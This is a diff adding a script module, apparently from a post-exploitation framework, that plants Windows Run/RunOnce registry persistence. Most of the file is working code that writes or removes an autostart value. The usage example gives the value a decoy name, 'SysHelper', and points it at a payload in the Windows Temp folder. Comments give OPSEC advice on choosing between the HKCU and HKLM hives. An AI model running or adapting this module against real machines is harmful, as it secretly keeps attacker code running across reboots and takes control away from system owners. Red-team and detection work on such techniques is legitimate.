@@ -1,0 +1,58 @@
+# run_key.cube - Run-key persistence: write a REG_SZ under
+# HKCU|HKLM \\...\\CurrentVersion\\Run, the classic autostart. Zero fork:
+# one RegSetKeyValueA through the reg lib (which also carries the
+# rollback twin del_value).
+#
+# Usage:
+#   cube> runbc persist.run_key name=SysHelper "value=C:\\Windows\\Temp\\csrv4.exe -n C:\\Windows\\Temp\\a.bc" hive=HKCU
+#   rollback: runbc persist.run_key name=SysHelper remove=yes hive=HKCU
+#
+# OPSEC: HKCU needs no admin and survives reboots of the same user;
+# HKLM needs admin and applies to every session - pick deliberately.
+# Rollback: remove=yes (leaves the key itself, deletes the value).
+#
+# META name: run_key
+# META desc: Run/RunOnce autostart value (HKCU default) with clean rollback
+# META platform: windows
+# META pack: persist
+# META arg: name "value name in the Run key" required
+# META arg: value "command line the value holds" required
+# META arg: hive "HKCU (default) or HKLM" default=HKCU choices=HKCU,HKLM
+# META arg: key "Run (default) or RunOnce" default=Run choices=Run,RunOnce
+# META arg: remove "yes = delete the value (rollback)" default=no choices=yes,no
+
+#import argv
+#import reg
+
+def main():
+    config.set("POLY", "FFI", 1)
+    rk_name = argv.get("name")
+    if rk_name == "":
+        print("usage: runbc persist.run_key name=<val> value=<cmdline> [hive=HKCU] [key=Run] [remove=yes]")
+        return 1
+    rk_hive_s = argv.get_def("hive", "HKCU")
+    rk_hive = reg.HKCU
+    if rk_hive_s == "HKLM":
+        rk_hive = reg.HKLM
+    rk_sub = "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\" + argv.get_def("key", "Run")
+    if argv.get_def("remove", "no") == "yes":
+        rk_rc = reg.del_value(rk_hive, rk_sub, rk_name)
+        if rk_rc == 0:
+            print("[run_key] removed: " + rk_hive_s + "\\" + rk_sub + " -> " + rk_name)
+            print("___JSON___{\"type\":\"persist_runkey\",\"action\":\"remove\",\"hive\":\"" + rk_hive_s + "\",\"key\":\"" + rk_sub + "\",\"name\":\"" + rk_name + "\"}")
+            return 0
+        print("[run_key] remove failed rc=" + str(rk_rc) + " (2=not found)")
+        return 1
+    rk_value = argv.get("value")
+    if rk_value == "":
+        print("usage: value= missing (the command line to persist)")
+        return 1
+    rk_rc = reg.write_str(rk_hive, rk_sub, rk_name, rk_value)
+    if rk_rc == 0:
+        print("[run_key] set: " + rk_hive_s + "\\" + rk_sub + " -> " + rk_name + " = " + rk_value)
+        print("___JSON___{\"type\":\"persist_runkey\",\"action\":\"set\",\"hive\":\"" + rk_hive_s + "\",\"key\":\"" + rk_sub + "\",\"name\":\"" + rk_name + "\",\"value\":\"" + rk_value + "\"}")
+        return 0
+    print("[run_key] write failed rc=" + str(rk_rc) + " (5=access denied: HKLM needs admin)")
+    return 1
+
+main()
